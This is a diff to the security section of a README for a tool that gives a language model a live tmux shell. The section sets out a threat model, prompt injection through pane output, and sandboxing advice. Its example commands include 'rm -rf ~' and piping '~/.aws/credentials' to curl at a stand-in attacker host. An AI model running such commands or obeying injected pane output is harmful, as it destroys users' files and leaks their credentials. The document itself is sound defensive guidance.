@@ -97,17 +97,107 @@ find .venv -type d -name "* 2" -exec rm -rf {} +
 
 ## Security
 
-**The LLM has a full shell.** Every `send_text` / `send_key` call runs whatever text the
-model produced, as your user, with access to your files, your network, and
-your credentials. This MVP does **no** sandboxing — that's the deployer's
-problem.
+### Threat model
 
-Run `tmuxllm` only inside an environment you are willing to have destroyed:
+**The LLM has a full shell.** `send_text` + `send_key` types arbitrary
+characters into a tmux pane; the pane runs them as your user with your
+environment, credentials, files, and network. `tmuxllm` does **no**
+sandboxing by design — per the design doc, that is the deployer's
+responsibility. The LLM is treated as **untrusted code** that happens to
+be able to hold a coherent conversation.
 
-- a dedicated VM,
-- an ephemeral container,
-- a fresh user account with restricted permissions,
-- or at minimum a scratch tmux session in a directory with nothing
-  important in it.
+Plan accordingly. A misaligned, jailbroken, prompt-injected, or simply
+confused model can:
 
-Do not point it at your daily-driver shell.
+- delete, exfiltrate, or modify any file your user can touch
+  (`rm -rf ~`, `cat ~/.aws/credentials | curl attacker.com`)
+- read API keys, SSH keys, browser cookies, session tokens,
+  `.env` files, `~/.netrc`, GPG keys, and cloud SDK configs
+- make outbound network calls (HTTP POST your history to a pastebin)
+- push to git repositories, open/close GitHub PRs, send Slack messages
+  if credentials are discoverable on disk
+- install packages, modify `$PATH`, rewrite `~/.zshrc`/`~/.bashrc`,
+  write cron / launchd / systemd units for persistence
+- attempt `sudo` (the built-in `password` pattern even has a priority
+  fast-path designed to answer sudo prompts within its echo window — the
+  LLM cannot know *your* password but a helpful user might type it in)
+
+### Less-obvious vectors
+
+**Prompt injection from pane output.** The reasoner's payload includes
+`capture-pane` output — which is under *the pane's* control. Any program
+the LLM runs can emit text that the next LLM call reads. A command like
+`curl attacker.com/steer.txt` can return a payload crafted to look like
+a system instruction. Treat pane output as adversarial input to the
+LLM, not as trusted context.
+
+**Secrets in the payload (and your LLM provider's logs).** `capture-pane`
+and the per-pane `pipe-pane` log capture whatever is rendered on screen.
+If the user types a password directly into the pane (e.g., to intervene
+in a sudo prompt before the LLM notices), it ends up in the scrollback,
+the pane log, the next LLM payload, and therefore the provider's request
+logs. Anthropic / OpenRouter / OpenAI / your local inference server
+receive full pane content. Assume the provider retains prompts.
+
+**The audit log is a file.** `tmuxllm` writes every byte the pane
+produces to `<log_dir>/tmuxllm-panelog-<socket>-<pane>.log`
+(default `log_dir` is `/tmp`; the path comes out of
+`TmuxClient.pane_log_path`). Contents inherit your umask — typically
+world-readable on a multi-user host. The file is not rotated or cleaned
+on exit. Clean it up explicitly when you're done if it matters, and
+set an explicit `log_dir` inside a private directory in multi-user
+deployments.
+
+### Mitigation (in rough order of protection)
+
+1. **A fresh VM.** Lightweight options: Lima (macOS), multipass, Vagrant,
+   a cheap cloud VM you destroy afterwards. Strongest isolation per
+   dollar of effort.
+2. **An ephemeral container.** `docker run --rm -it --network none
+   --read-only --tmpfs /tmp -v "$PWD:/work" <img>` gets you an isolated
+   FS, no network, and writable scratch. Remove `--network none` if the
+   LLM needs internet (e.g., `npm install`) and accept the risk.
+3. **A dedicated unprivileged user.** Create `tmuxllm` as a new user
+   with no sudo, restricted `$HOME`, no SSH keys. Use `setuid` or `sudo
+   -u tmuxllm` to invoke the agent.
+4. **User namespaces / rootless podman** with explicit capability drops.
+5. **A scratch directory on your main account.** The weakest option —
+   you still share `$HOME`, secrets, and network — but at least
+   `--pane` into a tmux session started in `/tmp/scratch/` gives the
+   model no obvious reason to reach up into `~/`.
+
+### Explicit don'ts
+
+- **Don't** point `tmuxllm` at your daily-driver shell — that pane has
+  access to every credential you have.
+- **Don't** run it with `sudo`, or inside a root shell, even
+  "temporarily".
+- **Don't** leave an API key on disk (`~/.env`, `~/.anthropic/key`)
+  that the LLM could read. Prefer `export` in a shell that the agent
+  doesn't inherit, or a secret manager.
+- **Don't** run against a pane you'll later forget is agent-driven and
+  paste secrets into — pane output goes to your LLM provider.
+- **Don't** set `log_dir` to a shared directory on a multi-user host
+  without tightening permissions.
+
+### What the library *does* enforce
+
+- The hook-bridge Unix socket is chmod 0o600 on creation
+  (`HookListener.run`) — only your user can write to it, so another
+  user on the host cannot synthesise hook events. There is a microwindow
+  between `bind()` and `chmod()` where permissions default to whatever
+  the umask permits; hostile-host deployments should tighten umask.
+- Pane-output logs at `pane_log_path(pane)` are pre-chmod'd 0o600
+  (`ensure_pane_log`), independent of umask. Existing files from prior
+  runs are also tightened on reuse.
+- Tool-level validation: `send_key` is gated by a curated enum; the
+  dispatcher rejects unknown key names so a compromised/confused
+  prompt-injection cannot escape the enum.
+- Signal routing in `send_signal` targets `tpgid` (foreground process
+  group), not `shell_pid`, and skips when `tpgid == shell_pid` — so
+  Ctrl-C on an idle shell is a no-op rather than a kill.
+- Malformed tool-call parser retry (`Reasoner.max_parser_retries`)
+  degrades to `observe` rather than shipping garbage to `send_text`.
+
+These are ergonomic safeguards, **not** security boundaries. Sandboxing
+is still your job.
